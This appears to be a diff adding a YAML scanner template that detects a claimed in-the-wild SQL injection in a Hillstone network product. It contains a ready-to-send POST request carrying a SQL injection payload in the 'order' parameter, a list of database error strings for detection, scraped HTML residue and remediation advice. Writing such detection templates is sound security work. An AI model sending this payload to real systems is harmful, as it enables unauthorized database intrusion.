@@ -1,0 +1,124 @@
+Id:
+VulnIde: 'vuln-Tss-4049'
+Name: '渗透安全HackTwo-【在野0day】山石网科SQL注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/base/../scan/getScanResult'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+      Sec-Fetch-User: ?1
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      ​
+      page=1&pageSize=1&order=desc,(SELECT+(CASE+WHEN+(6950%3d6950)+THEN+1+ELSE+6950*(SELECT+6950+FROM+INFORMATION_SCHEMA.TABLES)+END))&orderField=scanTime
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】渗透安全HackTwo-【在野0day】山石网科SQL注入漏洞
+  
+  【复现要点（语料节选）】
+  %3Cbr%3E渗透安全HackTwo-【在野0day】山石网科SQL注入漏洞%3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3EPOST /base/../scan/getScanResult HTTP/1.1
+  Host: 
+  Cache-Control: max-age=0
+  Sec-Ch-Ua: "Not A(Brand";v="99", "Google Chrome";v="121", "Chromium";v="121"
+  Sec-Ch-Ua-Mobile: ?0
+  Sec-Ch-Ua-Platform: "Windows"
+  Upgrade-Insecure-Requests: 1
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+  Sec-Fetch-Site: same-origin
+  Sec-Fetch-Mode: navigate
+  Sec-Fetch-User: ?1
+  Sec-Fetch-Dest: document
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9
+  Connection: close
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 149
+  page=1&pageSize=1&order=desc,(SELECT+(CASE+WHEN+(6950%3d6950)+THEN+1+ELSE+6950*(SELECT+6950+FROM+INFORMATION_SCHEMA.TABLES)+END))&orderField=scanTime%3C/pre%3E%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-2599）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=102599
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 渗透安全HackTwo-【在野0day】山石网科SQL注入漏洞
+    Description: |
+      【语料描述】渗透安全HackTwo-【在野0day】山石网科SQL注入漏洞
+      
+      【复现要点（语料节选）】
+      %3Cbr%3E渗透安全HackTwo-【在野0day】山石网科SQL注入漏洞%3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3EPOST /base/../scan/getScanResult HTTP/1.1
+      Host: 
+      Cache-Control: max-age=0
+      Sec-Ch-Ua: "Not A(Brand";v="99", "Google Chrome";v="121", "Chromium";v="121"
+      Sec-Ch-Ua-Mobile: ?0
+      Sec-Ch-Ua-Platform: "Windows"
+      Upgrade-Insecure-Requests: 1
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+      Sec-Fetch-Site: same-origin
+      Sec-Fetch-Mode: navigate
+      Sec-Fetch-User: ?1
+      Sec-Fetch-Dest: document
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh;q=0.9
+      Connection: close
+      Content-Type: application/x-www-form-urlencoded
+      Content-Length: 149
+      page=1&pageSize=1&order=desc,(SELECT+(CASE+WHEN+(6950%3d6950)+THEN+1+ELSE+6950*(SELECT+6950+FROM+INFORMATION_SCHEMA.TABLES)+END))&orderField=scanTime%3C/pre%3E%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-2599）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-2599)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-2599). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
